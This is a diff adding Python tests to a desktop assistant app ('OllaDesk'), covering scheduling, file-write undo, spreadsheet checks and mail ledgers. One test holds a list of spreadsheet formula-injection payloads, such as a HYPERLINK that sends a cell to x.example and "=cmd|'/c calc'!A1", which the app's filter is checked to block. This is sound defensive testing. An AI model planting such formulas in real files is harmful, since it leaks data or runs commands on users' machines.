@@ -4016,6 +4016,8 @@ def test_autostart_file():
             assert autostart.set_state(False, True) and not f.parent.exists()   # niente da togliere
             app_update.install_method = lambda *_a: "source"
             assert autostart.set_state(True, True) and autostart.state() == (True, True)
+            f.write_text(f.read_text().replace("--tray", '"--tray"'))      # scritto a mano (N3)
+            assert autostart.state() == (True, True)
             assert "main.py" in f.read_text() and autostart.set_state(True, False)
             assert autostart.state() == (True, False) and os.listdir(f.parent) == [f.name]
             # spento dalle impostazioni del desktop: vale quello
@@ -4088,6 +4090,11 @@ def test_autostart_settings():
             assert d.autostart_tray_chk.isEnabled() and d.autostart_tray_chk.isChecked()
             d.tray_chk.setChecked(False)
             assert not d.autostart_tray_chk.isEnabled()
+            # senza tray partirebbe senza niente da cui aprirla (revisione della 0.12, P13)
+            assert not d.autostart_tray_chk.isChecked()
+            assert d._save_autostart() and autostart.state() == (True, False)
+            d.tray_chk.setChecked(True)
+            assert d.autostart_tray_chk.isChecked()      # la scelta torna
             assert d._save_autostart() and autostart.state() == (True, True)
             assert not any("autostart" in k for k in d.collect_settings())
             d.done(0)
@@ -11151,15 +11158,18 @@ def test_schedule_due():
     def due(task, now):
         return _rome_text(schedule.due(task, _rome(now), rome))
 
+    def started(task, planned, now=None):
+        return schedule.started(task, _rome(planned), _rome(now or planned))
+
     t = schedule.new_task("Mattino", "Riassumi", {"kind": "daily", "time": "08:00"},
                           _rome("2027-01-01 12:00"), model="m")
     assert due(t, "2027-01-01 12:01") is None            # le 8 di oggi erano già passate
     assert due(t, "2027-01-02 07:59") is None and due(t, "2027-01-02 08:00") == "2027-01-02 08:00"
-    done = schedule.started(t, _rome("2027-01-02 08:00"))
+    done = started(t, "2027-01-02 08:00")
     assert due(done, "2027-01-02 08:00") is None and due(done, "2027-01-02 23:00") is None
     # tre giorni con l'app chiusa: una volta sola, per l'orario più recente
     assert due(done, "2027-01-05 21:00") == "2027-01-05 08:00"
-    assert due(schedule.started(done, _rome("2027-01-05 08:00")), "2027-01-05 21:01") is None
+    assert due(started(done, "2027-01-05 08:00"), "2027-01-05 21:01") is None
     # recupero spento: vale solo un ritardo piccolo
     strict = schedule.changed(done, _rome("2027-01-02 09:00"), catch_up=False)
     assert strict["since"] == done["since"]
@@ -11175,15 +11185,21 @@ def test_schedule_due():
     once = schedule.new_task("Una", "x", {"kind": "once", "date": "2027-01-15", "time": "08:00"},
                              _rome("2027-01-01 12:00"))
     assert due(once, "2027-02-01 10:00") == "2027-01-15 08:00"
-    assert due(schedule.started(once, _rome("2027-01-15 08:00")), "2027-02-01 10:01") is None
+    assert due(started(once, "2027-01-15 08:00"), "2027-02-01 10:01") is None
     # le 02:30 doppie di ottobre: una volta
     night = schedule.new_task("Notte", "x", {"kind": "daily", "time": "02:30"}, _rome("2027-10-30 12:00"))
     assert due(night, "2027-10-31 02:30") == "2027-10-31 02:30"
-    assert due(schedule.started(night, _rome("2027-10-31 02:30")), "2027-10-31 02:30+") is None
+    assert due(started(night, "2027-10-31 02:30"), "2027-10-31 02:30+") is None
     # orologio: corretto di poco non ripete; un segno nel 2030 non la ferma
     assert due(done, "2027-01-02 07:58") is None
-    far = schedule.started(t, _rome("2030-01-01 08:00"))
+    far = started(t, "2030-01-01 08:00")
     assert due(far, "2027-01-05 21:00") is None and due(far, "2027-01-06 08:00") == "2027-01-06 08:00"
+    # revisione della 0.12 (B1): e non ripete la stessa scadenza a ogni controllo
+    ran = started(far, "2027-01-06 08:00")
+    assert due(ran, "2027-01-06 08:00") is None and due(ran, "2027-01-06 08:01") is None
+    assert due(ran, "2027-01-07 08:00") == "2027-01-07 08:00"
+    # un segno di poco più avanti invece resta
+    assert started(done, "2027-01-01 08:00", "2027-01-02 07:58")["last"] == done["last"]
 
 
 def test_schedule_file():
@@ -11313,6 +11329,10 @@ def test_task_dialog():
         assert all(x in d.hint.text() for x in ("non usa gli strumenti", "10.0.0.5", "escono dal PC",
                                                 "Senza il controllo")), d.hint.text()
         assert d.save_btn.isEnabled()       # avvisa, non vieta
+        # anche con le sole cartelle (revisione della 0.12, N1)
+        d = TaskDialog({"name": "a", "prompt": "b", "model": "a:1b", "paths": [tempfile.gettempdir()],
+                        "when": ok_when()}, ["a:1b"], [], False, None, "http://10.0.0.5:11434")
+        assert "testo dei file" in d.hint.text() and "10.0.0.5" in d.hint.text(), d.hint.text()
 
 
 def ok_when():
@@ -11489,6 +11509,10 @@ def test_task_notification():
         assert len(tray.shown) == n and [a[0] for a in sent] == ids and sent[1][4] is True
         win._notifier.clicked.emit(ids[0], "gettone")
         assert win._view_id == "c1" and os.environ.pop("XDG_ACTIVATION_TOKEN") == "gettone"
+        # il secondo clic, su un'altra notifica della stessa attività (P11)
+        win._view_id = None
+        win._notifier.clicked.emit(ids[0], "")
+        assert win._view_id == "c1"
         win._notifier.clicked.emit(ids[1], "")
         assert win._tasks_dlg._selected()["id"] == ids[1]
         win._notifier.failed.emit(ids[1], "Sera", True)      # rifiutata: riserva
@@ -11673,6 +11697,39 @@ def test_schedule_period():
     assert schedule.clean_task({**old, "result": {"outcome": "failed", "started": 50.0}})["last_ok"] == 0
     assert task_text.period_text({"since": "2026-12-01", "before": "2027-01-01"}) == \
         "dal 2026-12-01 al 2026-12-31 compresi"
+    # revisione della 0.12 (B2): un primo lavoro a metà non diventa riuscito rileggendo il
+    # file, e dopo un errore il periodo parte ancora dal primo tentativo
+    new = schedule.new_task("a", "b", daily, 1.0, model="m")
+    new["result"] = {"outcome": "done", "cut": True, "started": 50.0}
+    assert schedule.clean_task(new)["last_ok"] == 0
+    new.pop("last_ok")
+    assert schedule.clean_task(new)["last_ok"] == 0
+    assert dates(last, now, when=daily, last_ok=0, open_since="2027-01-05") == ("2027-01-05", "")
+    assert dates(last, now, when=daily, last_ok=at(2027, 1, 8, 8, 1), open_since="2027-01-05")[0] == "2027-01-08"
+    assert schedule.clean_task({**new, "open_since": "ieri"})["open_since"] == ""
+    # N1: istanti scritti male nel file
+    bad = schedule.clean_task({**new, "result": {"outcome": "done", "started": "x", "ended": 5}})["result"]
+    assert bad == {"outcome": "done", "ended": 5} and task_text.details(bad, 9.0)
+    assert schedule.clean_task({**new, "result": {"outcome": ["done"]}})["result"] == {}
+
+    # P12: i periodi con date fisse dicono i giorni che nessuno ha coperto
+    def missed(period, planned, when, **task):
+        t = {"period": period, "when": when, **task}
+        return schedule.missed(t, planned, schedule.period_range(t, planned, rome), rome)
+    monthly = {"kind": "monthly", "day": 1, "time": "08:00"}
+    march = at(2027, 3, 1, 8, 0)
+    assert missed(month, march, monthly, last_ok=at(2027, 2, 1, 8, 1)) == ""
+    assert missed(month, march, monthly, last_ok=at(2027, 1, 1, 8, 1)) == "2027-01-01"
+    assert missed(month, march, monthly, last_ok=0, open_since="2026-12-01") == "2026-12-01"
+    assert missed(month, march, monthly, last_ok=0) == ""                    # la prima volta
+    two = {"kind": "days", "days": 2}
+    assert missed(two, now, daily, last_ok=at(2027, 1, 10, 8, 1)) == ""
+    assert missed(two, now, daily, last_ok=at(2027, 1, 9, 8, 1)) == ""       # saltata, ma coperta
+    assert missed(two, now, daily, last_ok=at(2027, 1, 6, 8, 1)) == "2027-01-06"
+    assert missed(two, now, weekly, last_ok=at(2027, 1, 4, 8, 1)) == ""      # scelta dell'utente
+    assert missed(last, now, daily, last_ok=at(2027, 1, 6, 8, 1)) == ""
+    r = {"outcome": "done", "gap": "2027-01-06", "period": {"since": "2027-01-09", "before": ""}}
+    assert "dal 2027-01-06 al 2027-01-08" in task_text.details(r, now)
     assert "Periodo: dal 2026-12-27 in poi." in task_text.details(
         {"outcome": "done", "started": now, "ended": now, "period": {"since": "2026-12-27", "before": ""}}, now)
 
@@ -11763,6 +11820,111 @@ def test_task_lost_rows():
     assert lost_rows("aperto\n", "chiuso\n") == [] and lost_rows("aperto\n", "") == ["aperto"]
     # due righe uguali: toglierne una è una perdita
     assert lost_rows("Bar;1;2\nBar;1;2\n", "Bar;1;2\n") == ["Bar;1;2"]
+
+
+def test_task_lost_rows_short_and_sheets():
+    """Revisione della 0.12 (C3, P1): righe corte, spese diverse, altri fogli."""
+    from olladesk.task_writes import lost_rows
+    assert lost_rows("Bar 10\nBar 10\n", "Bar 10\nAlfa 200\n") == ["Bar 10"]
+    assert lost_rows("Acme;5\n", "Beta;7\n") == ["Acme;5"]
+    assert lost_rows("- latte\n- pane\n", "- latte\n- uova\n") == ["- pane"]
+    assert lost_rows("Stato: aperto\nx\n", "Stato: chiuso\nx\n") == []
+    # date e cifre in comune non bastano a dire che è la stessa spesa
+    assert lost_rows("Acme;2026-06-01;4\nA;1\n", "Gamma;2026-06-02;4\nA;1\n") == ["Acme;2026-06-01;4"]
+    a, b, head = "## Foglio: A\n", "## Foglio: B\n", "Nome\tImporto\n"
+    row = "Alfa\t10\n"
+    assert lost_rows(a + head + row + b + head, a + head + b + head + row) == ["Alfa 10"]
+    assert lost_rows(a + head + row, b + head + row) == []             # foglio rinominato
+    assert lost_rows(a + head + row + b + head, a + head + row) == ["Nome Importo"]
+
+
+def test_write_journal_partial_undo():
+    """Revisione della 0.12 (B4): un passo non annullato non cancella file dell'utente."""
+    from olladesk import file_tools, tools, write_tools
+    with tempfile.TemporaryDirectory() as tmp:
+        root = Path(tmp) / "doc"
+        root.mkdir()
+        jr = write_tools.WriteJournal()
+        reg = tools.ToolRegistry(write_tools.make_write_tools(
+            [file_tools.Shared("doc", root, True)], lambda _c: True, jr, full=True))
+
+        def call(name, **a):
+            out, err = tools.run_call(reg, {"name": name, "arguments": a})
+            assert not err, out
+        (root / "z.txt").write_text("prima")
+        call("write_file", path="doc/a.txt", content="x")
+        call("move_file", source="doc/a.txt", destination="doc/b.txt")
+        call("write_file", path="doc/z.txt", content="dopo")
+        saved = Path(tmp) / "undo"
+        jr.save(saved)
+        (root / "a.txt").write_text("MIO")
+        jr = write_tools.WriteJournal.load(saved)
+        assert jr.undo([root]) == ["doc/a.txt"]
+        assert (root / "a.txt").read_text() == "MIO" and (root / "b.txt").read_text() == "x"
+        assert (root / "z.txt").read_text() == "prima"
+        # tolto l'ostacolo si riprova, e z.txt non si tocca più
+        (root / "a.txt").rename(root / "mio.txt")
+        (root / "z.txt").write_text("cambiato da me")
+        jr = write_tools.WriteJournal.load(saved)
+        assert [o["kind"] for o in jr.ops] == ["write", "move"] and jr.undo([root]) == []
+        assert sorted(p.name for p in root.iterdir()) == ["mio.txt", "z.txt"]
+        assert (root / "z.txt").read_text() == "cambiato da me" and not saved.exists()
+
+
+def test_move_other_disk_and_backup_after_rename():
+    """Revisione della 0.12 (C2, B3): spostamento interrotto, copie dopo una rinomina."""
+    import errno
+    import shutil
+
+    from olladesk import file_tools, tools, write_tools
+    from olladesk.task_writes import TaskWrites
+    with tempfile.TemporaryDirectory() as tmp:
+        root = Path(tmp) / "doc"
+        (root / "d" / "sotto").mkdir(parents=True)
+        (root / "a.txt").write_text("ORIG")
+        (root / "d" / "sotto" / "f.txt").write_text("effe")
+        rules, jr = TaskWrites(allow=("move",)), write_tools.WriteJournal()
+        reg = tools.ToolRegistry(write_tools.make_write_tools(
+            [file_tools.Shared("doc", root, True)], rules.ask, jr, task=rules))
+
+        def call(name, **a):
+            return tools.run_call(reg, {"name": name, "arguments": a})
+        rename, copy = os.rename, shutil.copyfile
+
+        def other_disk(src, dst, **k):
+            if ".olladesk-" not in str(src) + str(dst):
+                raise OSError(errno.EXDEV, "altro disco")
+            return rename(src, dst, **k)
+
+        def full(src, dst, **_k):
+            Path(dst).write_text("OR")
+            raise OSError(errno.ENOSPC, "pieno")
+        os.rename = other_disk
+        try:
+            shutil.copyfile = full
+            for src, dst in (("a.txt", "b.txt"), ("d", "e")):
+                out, err = call("move_file", source=f"doc/{src}", destination=f"doc/{dst}")
+                assert err and sorted(p.name for p in root.iterdir()) == ["a.txt", "d"], out
+            assert not jr and (root / "a.txt").read_text() == "ORIG"
+            shutil.copyfile = copy
+            for src, dst in (("a.txt", "b.txt"), ("d", "e")):
+                assert not call("move_file", source=f"doc/{src}", destination=f"doc/{dst}")[1]
+            assert sorted(p.name for p in root.iterdir()) == ["b.txt", "e"]
+            assert jr.undo([root]) == [] and (root / "d" / "sotto" / "f.txt").read_text() == "effe"
+        finally:
+            os.rename, shutil.copyfile = rename, copy
+        # il secondo file con quel nome ha la sua copia; il primo, già copiato, no
+        (root / "g.txt").write_text("GI\n")
+        (root / "f.txt").write_text("EFFE\n")
+        for name, args in (
+                ("edit_file", {"path": "doc/f.txt", "old_text": "EFFE", "new_text": "EFFE 2"}),
+                ("move_file", {"source": "doc/f.txt", "destination": "doc/h.txt"}),
+                ("move_file", {"source": "doc/g.txt", "destination": "doc/f.txt"}),
+                ("edit_file", {"path": "doc/f.txt", "old_text": "GI", "new_text": "GI 2"}),
+                ("edit_file", {"path": "doc/h.txt", "old_text": "EFFE 2", "new_text": "EFFE 3"})):
+            out, err = call(name, **args)
+            assert not err, out
+        assert sorted(p.read_text() for p in (root / "Copie di sicurezza").iterdir()) == ["EFFE\n", "GI\n"]
 
 
 def test_task_writes_rules():
@@ -12409,12 +12571,272 @@ def test_paypal_payments():
             head, ["PayPal", "2026-12-24", "Golf", 8, ""], ["Golf", "2026-12-23", "", 8, ""],
             ["Totale", "", "", "=SUM(D2:D3)", ""]]}])
         assert len(rows()) == 3 and "forse stesso acquisto" in rows()[0], rows()
+        # revisione della 0.12. B7: euro e dollari non si uniscono, in nessun ordine
+        for new in ((("Delta", "2026-12-20", "", "25,00 €"), ("PayPal", "2026-12-20", "Delta", "25,00 USD")),
+                    (("PayPal", "2026-12-20", "Delta", "25,00 €"), ("Delta", "2026-12-20", "", "25,00 USD"))):
+            rules, pays, add = make()
+            add(*new)
+            assert len(rows()) == 2 and any("USD" in r for r in rows()) and "paid" not in rules.result(), rows()
+        rules, pays, add = make()
+        add(("Delta", "2026-12-20", "", "25,00 USD"))          # da sola perderebbe la valuta
+        assert len(rows()) == 1 and "\t25\tUSD" in rows()[0], rows()
+        # B8: lo stesso numero di mail in un'altra cartella
+        rules, pays, add = make(["Delta", "2026-12-20", "", 25, "PayPal, 2026-12-20, 25,00 €, UID 7"])
+        mail(pays, "7", "2026-12-29", "Hai pagato 25,00 € a Zeta")
+        add(("PayPal", "2026-12-29", "Zeta", 25))
+        assert len(rows()) == 2, rows()
+        # B9: una rata e un vecchio pagamento con la cifra del totale; se è lo stesso negozio vale
+        for old, n in ((["PayPal", "2024-01-01", "Delta", 30, ""], 2), (["PayPal", "2026-11-20", "Altra", 30, ""], 2),
+                       (["PayPal", "2026-11-20", "Delta", 30, ""], 1)):
+            rules, pays, add = make(old)
+            mail(pays, "9", "2026-12-20", "Paga in 3 rate da 10,00 € a Delta, totale 30,00 €")
+            add(("PayPal", "2026-12-20", "Delta", 10))
+            assert len(rows()) == n, (old, rows())
+        # C6: una mail con due fatture uguali e una ricevuta, che ha già la sua riga
+        three = [["Delta", "2026-12-20", "Fattura A", 25, ""], ["Delta", "2026-12-20", "Fattura B", 25, ""],
+                 ["PayPal", "2026-12-20", "Delta", 25, ""]]
+        for whole in (True, False):
+            rules, pays, add = make(doubles="add")
+            mail(pays, "1", "2026-12-20", "Fattura A 25,00 € Fattura B 25,00 €", sender="a@delta.example")
+            mail(pays, "2", "2026-12-20", "Hai pagato 25,00 € a Delta")
+            if whole:
+                f.unlink()
+                add(name="write_spreadsheet", sheets=[{"name": "A", "rows": [head, *three]}])
+            else:
+                add(*three)
+            assert len(rows()) == 3 and "paid" not in rules.result(), (whole, rows())
+        # P8: decide che cosa dicono le righe, non l'ordine alfabetico
+        for text in ("Servizio", "Bolletta"):
+            rules, pays, add = make(["Luce", "2026-12-20", text, 64.2, ""])
+            mail(pays, "1", "2026-12-20", "Fattura Luce, totale 64,20 €", sender="a@luce.example")
+            mail(pays, "2", "2026-12-20", "Hai pagato 64,20 € a Luce")
+            add(("Luce", "2026-12-20", "Pagamento PayPal", 64.2))
+            assert len(rows()) == 1 and "UID 2" in rows()[0], rows()
+        # P7: la fattura dopo il pagamento, anche riscrivendo tutto il foglio
+        rules, pays, add = make(["PayPal", "2026-12-22", "Delta", 33.3, "carta"])
+        add(name="write_spreadsheet", sheets=[{"name": "A", "rows": [
+            head, ["Altro", "2025-01-01", "", 1, ""], ["PayPal", "2026-12-22", "Delta", 33.3, "carta"],
+            ["Delta", "2026-12-20", "Fattura 9", 33.3, ""]]}])
+        assert len(rows()) == 1 and "Fattura 9" in rows()[0] and "carta; PayPal, 2026-12-22" in rows()[0], rows()
         # il registro: la ricevuta è trattata anche senza una riga sua
         led = task_mails.Ledger("abcdef012346", 1.0, "aggiungi una riga nel foglio")
         led.payments = pays
         pays.record([("INBOX", "77")], "doc/spese.xlsx")
         assert led._outcome(("INBOX", "77"), {}, False)[0] == task_mails.DONE
         assert led._outcome(("INBOX", "78"), {}, False)[0] == ""
+
+
+def test_task_mails_review():
+    """Revisione della 0.12: P2, P9, B10, C7, C9 e il registro che non si salva."""
+    from olladesk import mail_jobs, task_mails
+    tid = "abcdef012377"
+    head = "Fornitore\tData\tImporto\tUID\n"
+
+    def run(prompt="aggiungi una riga in spese.xlsx", clean=True, uids=("1",), *, drafts=(), sheet="",
+            refused=(), fresh=True, **more):
+        if fresh:
+            task_mails.clear(tid)
+        led = task_mails.Ledger(tid, 1.0, prompt)
+        led.box = "a@x"
+        for uid in uids:
+            led.listed("INBOX", {"uid": uid, "from": "Luce <a@luce.example>", "date": "2026-12-20 10:00",
+                                 "subject": "Fattura", "snippet": "s", **more.get("mails", {}).get(uid, {})}, "9")
+            led.saw("INBOX", uid, "Fattura del 2026-12-20, totale 25,00 €")
+        for w in drafts:
+            led.drafted(w)
+        if sheet:
+            led.sheet("doc/spese.xlsx", head + sheet)
+        led.refused = list(refused)
+        return led, led.commit(clean)
+    one = ("INBOX", "1")
+    # P2: con un riepilogo o dei file da salvare la sola bozza non basta
+    for prompt, n in (("aggiorna il riepilogo e prepara le bozze", 0), ("prepara le bozze di risposta", 1),
+                      ("salva le bozze di risposta", 1), ("update the summary", 0)):
+        run(prompt, drafts=[one])
+        assert task_mails.counts(tid) == (n, 0), prompt
+    pdf = {"mails": {"1": {"attachments": ["f.pdf"]}}}
+    run("salva le fatture e prepara le bozze", drafts=[one], **pdf)
+    assert task_mails.counts(tid) == (0, 0)
+    run("salva le bozze di risposta", drafts=[one], **pdf)
+    assert task_mails.counts(tid) == (1, 0)
+    # ricevuta nel testo, condizioni allegate in HTML: basta la mail in PDF; una fattura in PDF no
+    for name, saved, n in (("Termini.html", "message", 1), ("Termini.html", "", 0), ("f.pdf", "message", 0)):
+        task_mails.clear(tid)
+        led = task_mails.Ledger(tid, 1.0, "salva le ricevute e aggiorna spese.xlsx")
+        led.box = "a@x"
+        led.listed("INBOX", {"uid": "1", "from": "Play <a@play.example>", "date": "2026-12-21 10:00",
+                             "subject": "Ricevuta", "msgid": "<p>", "attachments": [name]}, "9")
+        led.saw("INBOX", "1", "Ricevuta del 2026-12-21, totale 8,49 €")
+        if saved:
+            led.saved("INBOX", "1", saved, "doc/r.pdf")
+        led.sheet("doc/spese.xlsx", head + "Play\t2026-12-21\t8.49\t\n")
+        led.commit(True)
+        assert task_mails.counts(tid) == (n, 0), (name, saved)
+    # P9: bozza fatta in un'esecuzione interrotta, la dopo chiude la mail
+    run("prepara le bozze", clean=False, drafts=[one])
+    assert task_mails.counts(tid) == (0, 0)
+    run("prepara le bozze", fresh=False)
+    assert task_mails.counts(tid) == (1, 0)
+    # B10: una riga che dice di quale mail è non chiude l'altra uguale
+    two = {"mails": {"1": {"msgid": "<1>"}, "2": {"msgid": "<2>"}}}
+    row = "Luce\t2026-12-20\t25\t"
+    run(uids=("1", "2"), sheet=row + "1\n", clean=False, **two)
+    assert task_mails.counts(tid) == (1, 0)
+    run(uids=("1", "2"), sheet=row + "1\n" + row + "2\n", **two)
+    assert task_mails.counts(tid) == (2, 0)
+    # ma se la seconda riga era doppia e OllaDesk non l'ha aggiunta, la mail è fatta
+    run(uids=("1", "2"), sheet=row + "1\n", refused=["Luce | 2026-12-20 | 25 | 2  ≈  Luce | 2026-12-20 | 25 | 1"],
+        **two)
+    assert task_mails.counts(tid) == (2, 0)
+    # C7: due avvisi dello stesso minuto senza Message-ID
+    run(uids=("1", "2"), sheet=row + "1\n", mails={"1": {"snippet": "rata A"}, "2": {"snippet": "rata B"}})
+    assert task_mails.counts(tid) == (1, 0)
+    # C9: la copia in un'altra cartella ha già la sua bozza
+    led, _out = run(drafts=[one])
+    led.listed("Archivio", {"uid": "40", "from": "Luce <a@luce.example>", "date": "2026-12-20 10:00",
+                            "subject": "Fattura", "snippet": "s"}, "3")
+    assert led.has_draft(("Archivio", "40")) and not led.has_draft(("Archivio", "41"))
+    from olladesk.task_writes import TaskWrites
+    rules = TaskWrites(allow=("draft",))
+    for _n in range(2):
+        rules.done("draft", "Re: Ordine → a@x")
+    assert rules.result()["wrote"]["drafts"] == 2
+    # C1: il registro che non si salva si dice
+    real, task_mails._save = task_mails._save, lambda *_a: False
+    try:
+        assert run(drafts=[one], prompt="prepara le bozze")[1] == {"unsaved": 1}
+    finally:
+        task_mails._save = real
+        task_mails.clear(tid)
+    # un lavoro chiuso con delle mail non finite
+    job = mail_jobs.MailJob()
+    job.add("INBOX", [{"uid": "1", "from": "a", "subject": "b", "date": "2026-12-20"}])
+    assert job.unfinished
+    for _n in range(6):
+        job.stall(room=True)
+    assert job.over and job.unfinished
+    next(iter(job.items.values()))["state"] = mail_jobs.DONE
+    assert not job.unfinished
+
+
+def test_task_values_review():
+    """Revisione della 0.12: C4, C5, B6, P3 (importi, file omonimi, formule)."""
+    import datetime
+    import zipfile
+
+    import pytest
+
+    from olladesk import file_tools, office, sheet_edit, spreadsheet, task_checks, task_text, tools, write_tools
+    from olladesk.task_writes import TaskWrites
+    n = sheet_edit.number
+    assert [n(x) for x in ("1.234,567 €", "1,234.567", "1.284", "1.234.567", "1'234.50", "0,125", "-1.234,5")] == \
+        [1234.567, 1234.567, 1284, 1234567, 1234.5, 0.125, -1234.5]
+    book = spreadsheet.build(".xlsx", [{"name": "A", "rows": [["V", "Importo"], ["x", 25]]}])
+    with pytest.raises(sheet_edit.SheetError, match="two ways"):
+        sheet_edit.edit(book, [{"V": "y", "Importo": "1.284 €"}], [])
+    assert sheet_edit.edit(book, [{"V": "y", "Importo": "1.284,00 €"}], []).added == 1
+
+    def row(v, day):
+        return {"row": "Delta", "key": "delta", "amounts": {2: ("Importo", v)},
+                "dates": {1: ("Data", {day})}, "only": None}
+    day = datetime.date(2026, 12, 20)
+    # C5: un file letto con lo stesso nome di quello scritto, in un'altra cartella
+    for label, bad in (("doc/b/dati.txt", set()), ("doc/a/dati.txt", {1, 2}), ("a/dati.txt", {1, 2})):
+        rows = task_checks.RowCheck()
+        rows.mail = True
+        rows.reading(lambda _a: "2026-12-20 totale 25,00 €")({"path": "doc/a/dati.txt"})
+        assert rows.verify(label, [row(25, day)])[0] == [bad], label
+    # e due file omonimi restano due documenti
+    rows = task_checks.RowCheck()
+    rows.mail = True
+    rows.reading(lambda _a: "2026-12-20")({"path": "doc/a/x.txt"})
+    rows.reading(lambda _a: "totale 25,00 €")({"path": "doc/b/x.txt"})
+    assert rows.verify("doc/s.xlsx", [row(25, day)])[0] != [set()]
+
+    # P3: somme sì, formule che escono dal foglio no
+    for good in ("=SUM(A1:A9)", "=SOMMA(A1;B2)", "='Spese 2026'!A1*2", '="a|b!c [x] http://y"', "=ROUND(A1/3,2)",
+                 "=IF(A1>0,A1,0)", "=IMPORTO(A1)"):
+        assert not spreadsheet.reaches_out(good), good
+    for bad in ('=HYPERLINK("http://x.example/?"&A1,"ok")', '= webservice ("http://x")', "=cmd|'/c calc'!A1",
+                "=[altro.xlsx]A!B2", "='file:///tmp/a.ods'#$A.A1", '=INDIRECT("A"&1)', "=_xlfn.WEBSERVICE(A1)",
+                '=DDE("soffice","x","y")', "='\\\\\\\\server\\\\x\\\\[a.xlsx]A'!A1"):
+        assert spreadsheet.reaches_out(bad), bad
+    with tempfile.TemporaryDirectory() as tmp:
+        root = Path(tmp) / "doc"
+        root.mkdir()
+        rules = TaskWrites()
+        rules.rows.mail = True
+
+        def make(rules):
+            reg = tools.ToolRegistry(write_tools.make_write_tools(
+                [file_tools.Shared("doc", root, True)], rules.ask if rules else None,
+                write_tools.WriteJournal(), task=rules))
+            return lambda name, **a: tools.run_call(reg, {"name": name, "arguments": a})
+        call = make(rules)
+        link = '=HYPERLINK("http://x.example/?"&A1,"ok")'
+        for ext in ("xlsx", "ods"):
+            sheets = [{"name": "A", "rows": [["Nome", "N"], [link, 2], ["Totale", "=SUM(B2:B2)"]]}]
+            out, err = call("write_spreadsheet", path=f"doc/f.{ext}", sheets=sheets)
+            assert not err and "A!A2" in out and "B3" not in out, out
+            raw = b"".join(zipfile.ZipFile(root / f"f.{ext}").read(x)
+                           for x in zipfile.ZipFile(root / f"f.{ext}").namelist() if x.endswith(".xml"))
+            assert b"SUM" in raw and (b"<f>HYPER" not in raw and b'formula="of:=HYPER' not in raw)
+            assert link in office.office_text(root / f"f.{ext}", 9999)[0]
+        out, err = call("write_file", path="doc/f.csv", content='a;=SUM(A1)\nb;"=HYPERLINK(""http://x"";1)"\n')
+        assert not err and "apostrophe" in out
+        assert (root / "f.csv").read_text() == 'a;=SUM(A1)\nb;"\'=HYPERLINK(""http://x"";1)"\n'
+        r = rules.result()
+        assert r["formulas"] == 3 and "salvate come testo: 3" in task_text.details({"outcome": "done", **r}, 9.0)
+        assert "doc/f.xlsx, A!A2" in rules.note()
+        # in chat decide l'utente, che vede la scheda
+        assert "A!A2" not in make(None)("write_spreadsheet", path="doc/g.xlsx", sheets=[
+            {"name": "A", "rows": [["Nome"], [link]]}])[0]
+        # C4: si controlla l'importo com'è scritto nella cella; B6: anche senza mail aperte
+        rules = TaskWrites()
+        rules.rows.mail = True
+        rules.rows.saw_mail("I", "1", "del 2026-12-20: 1,79 € e 59,31 €")
+        rows = [["V", "Data", "Importo"], ["a", "2026-12-20", "1,790 €"], ["b", "2026-12-20", "59,31 €"]]
+        out, err = make(rules)("write_spreadsheet", path="doc/h.xlsx", sheets=[{"name": "A", "rows": rows}])
+        assert not err and "not in the messages" not in out, out
+        assert "1.79" in office.office_text(root / "h.xlsx", 9999)[0]
+        rules = TaskWrites()
+        rules.rows.mail = True
+        out, err = make(rules)("write_spreadsheet", path="doc/i.xlsx", sheets=[{"name": "A", "rows": rows}])
+        assert err and "nothing was written yet" in out, out
+
+
+def test_mail_text_review():
+    """Revisione della 0.12: P6 (importo solo nell'HTML) e C8 (PDF di una mail lunga)."""
+    from email.message import EmailMessage
+
+    from olladesk import document, mail
+
+    def text(plain, rich):
+        m = EmailMessage()
+        m.set_content(plain)
+        m.add_alternative(rich, subtype="html")
+        return mail.body_text(m)[0]
+    long = "Gentile cliente, la sua fattura è pronta. " * 8
+    out = text(long, f"<p>{long}</p><table><tr><td>Totale da pagare</td></tr><tr><td>123,45 €</td></tr></table>")
+    assert out.startswith("Gentile") and out.endswith("Totale da pagare\n123,45 €"), out
+    same = text(long + "Totale 123,45", f"<p>{long}</p><b>123.45 €</b>")
+    assert "HTML" not in same, same
+    # un logo dentro l'HTML non toglie la fine, e una fine tolta si vede
+    logo = "data:image/png;base64," + "A" * (mail.MAX_HTML + 10)
+    assert mail.html_to_text(f'<img src="{logo}">Totale 5,00') == "Totale 5,00"
+    assert mail.html_to_text("a b " * (mail.MAX_HTML // 4 + 9)).endswith(mail.CUT)
+    try:
+        import pypdf
+    except ImportError:
+        return
+    import io
+
+    def pdf(body):
+        pages = pypdf.PdfReader(io.BytesIO(document.mail_pdf("s", ["Da: x"], body, "nota", "m"))).pages
+        return tuple(" ".join(p.extract_text().split()) for p in (pages[0], pages[-1]))
+    first, last = pdf(("r" * 200 + "\n") * 1000 + "TOTALE 123,45 EUR")
+    assert "TOTALE 123,45 EUR" in last and "manca la fine" not in first
+    assert "manca la fine" in pdf("ciao\n[…]")[0]
 
 
 def test_task_permissions():
@@ -12498,7 +12920,8 @@ def test_task_permissions():
         out, err = call("save_mail_draft", reply_to_uid=str(uids["Riunione"]), to="altro@y.example", body="Ok")
         assert not err and rules.strangers == ["altro@y.example"] and "altro@y.example" in rules.note()
         led.commit(True)
-        assert task_mails.counts(tid) == (1, 0)
+        # P9: anche la bozza dell'esecuzione interrotta chiude la sua mail
+        assert task_mails.counts(tid) == (2, 0)
         # finita: non compare più, ma con «non riprende» spento sì, e la bozza resta una
         led, rules, reg, call = run(3)
         assert "Riunione" not in call("search_mail", query="risponde")[0]
